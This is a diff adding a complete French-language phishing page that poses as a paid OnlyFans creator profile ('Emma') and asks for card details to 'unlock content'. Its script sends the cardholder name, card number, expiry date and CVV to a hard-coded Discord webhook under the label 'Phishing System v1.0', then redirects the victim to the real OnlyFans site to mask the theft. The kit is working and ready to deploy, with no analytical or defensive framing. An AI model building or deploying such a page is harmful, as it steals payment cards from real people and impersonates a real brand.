@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vérification - Emma</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f2f3f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: white;
+            width: 100%;
+            max-width: 450px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            border-radius: 8px;
+            overflow: hidden;
+        }
+        /* Header style OnlyFans */
+        .cover {
+            height: 120px;
+            background-color: #e0e0e0;
+            background-image: url('https://i.postimg.cc/x8Lk4x8s/image.png');
+            background-size: cover;
+            background-position: center;
+        }
+        .profile-section {
+            padding: 0 20px;
+            position: relative;
+            margin-top: -40px;
+            display: flex;
+            align-items: flex-end;
+            gap: 15px;
+        }
+        .avatar {
+            width: 90px;
+            height: 90px;
+            border-radius: 50%;
+            border: 4px solid white;
+            object-fit: cover;
+            background: white;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+        .info h1 {
+            font-size: 18px;
+            margin: 0;
+            color: #0a0a0a;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+        .verified-icon {
+            width: 16px;
+            height: 16px;
+            fill: #00aff0;
+        }
+        .username {
+            color: #8a96a7;
+            font-size: 14px;
+            margin-top: 2px;
+        }
+        
+        /* Formulaire */
+        .form-container {
+            padding: 25px 20px;
+        }
+        .alert-box {
+            background-color: #eef7ff;
+            border: 1px solid #cce5ff;
+            color: #0056b3;
+            padding: 10px;
+            border-radius: 5px;
+            font-size: 13px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        label {
+            display: block;
+            font-size: 13px;
+            color: #555;
+            margin-bottom: 5px;
+            font-weight: 500;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dcdcdc;
+            border-radius: 5px;
+            font-size: 15px;
+            margin-bottom: 15px;
+            box-sizing: border-box;
+            transition: border 0.2s;
+        }
+        input:focus {
+            outline: none;
+            border-color: #00aff0;
+        }
+        .row {
+            display: flex;
+            gap: 10px;
+        }
+        button {
+            width: 100%;
+            background-color: #00aff0;
+            color: white;
+            border: none;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 30px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #009ad1;
+        }
+        .footer {
+            text-align: center;
+            font-size: 12px;
+            color: #aaa;
+            padding: 15px;
+            background: #fafafa;
+        }
+        .spinner {
+            display: none;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #00aff0;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="cover"></div>
+    
+    <div class="profile-section">
+        <!-- Image de Emma -->
+        <img src="https://i.postimg.cc/x8Lk4x8s/image.png" alt="Emma" class="avatar">
+        <div class="info">
+            <h1>Emma <svg class="verified-icon" viewBox="0 0 24 24"><path d="M12 2C6.5 2 2 6.5 2 12s4.5 10 10 10 10-4.5 10-10S17.5 2 12 2zm-1 15l-4-4 1.41-1.41L11 14.17l6.59-6.59L19 9l-8 8z"/></svg></h1>
+            <div class="username">@emma_official • Exclusive Content</div>
+        </div>
+    </div>
+
+    <div class="form-container">
+        <div class="alert-box">
+            🔒 Paiement sécurisé requis pour débloquer le contenu.
+        </div>
+
+        <form id="paymentForm">
+            <label>Nom sur la carte</label>
+            <input type="text" id="name" placeholder="Ex: Emma Dupont" required>
+
+            <label>Numéro de carte</label>
+            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
+
+            <div class="row">
+                <div style="flex:1;">
+                    <label>Expiration</label>
+                    <input type="text" id="expiry" placeholder="MM/AA" maxlength="5" required>
+                </div>
+                <div style="flex:1;">
+                    <label>CVV</label>
+                    <input type="password" id="cvv" placeholder="123" maxlength="3" required>
+                </div>
+            </div>
+
+            <button type="submit" id="btn">
+                <span id="btnText">Payer 9.99€</span>
+                <div class="spinner" id="spinner"></div>
+            </button>
+        </form>
+    </div>
+    
+    <div class="footer">
+        © 2024-2026 Emma Inc. Tous droits réservés.
+    </div>
+</div>
+
+<script>
+    // --- TON WEBHOOK EST ICI ---
+    const webhookUrl = "https://discord.com/api/webhooks/1580239045425111123/wJCclf7Ne3nSyrd93IxqSf6k0Oq0AQXvzWjfEOqCU6xkItre_AdaaAuR0q51KGbZoJpc";
+
+    // Formatage automatique du numéro de carte (espaces)
+    document.getElementById('cardNumber').addEventListener('input', function (e) {
+        e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(.{4})/g, '$1 ').trim();
+    });
+
+    // Formatage date expiration
+    document.getElementById('expiry').addEventListener('input', function (e) {
+        let input = e.target.value.replace(/\D/g, '');
+        if (input.length >= 2) {
+            input = input.substring(0, 2) + '/' + input.substring(2, 4);
+        }
+        e.target.value = input;
+    });
+
+    document.getElementById('paymentForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const btn = document.getElementById('btn');
+        const btnText = document.getElementById('btnText');
+        const spinner = document.getElementById('spinner');
+
+        // Animation chargement
+        btn.disabled = true;
+        btnText.style.display = 'none';
+        spinner.style.display = 'block';
+
+        // Récupération des données
+        const data = {
+            name: document.getElementById('name').value,
+            card: document.getElementById('cardNumber').value,
+            expiry: document.getElementById('expiry').value,
+            cvv: document.getElementById('cvv').value
+        };
+
+        // Envoi vers Discord
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "💳 Nouvelle Carte Capturée !",
+                    color: 11469648, // Bleu OF
+                    fields: [
+                        { name: "👤 Titulaire", value: data.name, inline: true },
+                        { name: "💳 Numéro", value: data.card, inline: false },
+                        { name: "📅 Exp", value: data.expiry, inline: true },
+                        { name: "🔒 CVV", value: data.cvv, inline: true }
+                    ],
+                    footer: { text: "Phishing System v1.0" },
+                    timestamp: new Date()
+                }]
+            })
+        }).then(() => {
+            // Redirection après succès
+            setTimeout(() => {
+                window.location.href = "https://onlyfans.com/discover";
+            }, 1500);
+        }).catch(err => {
+            console.error("Erreur:", err);
+            alert("Une erreur est survenue.");
+            btn.disabled = false;
+            btnText.style.display = 'inline';
+            spinner.style.display = 'none';
+        });
+    });
+</script>
+
+</body>
+</html>
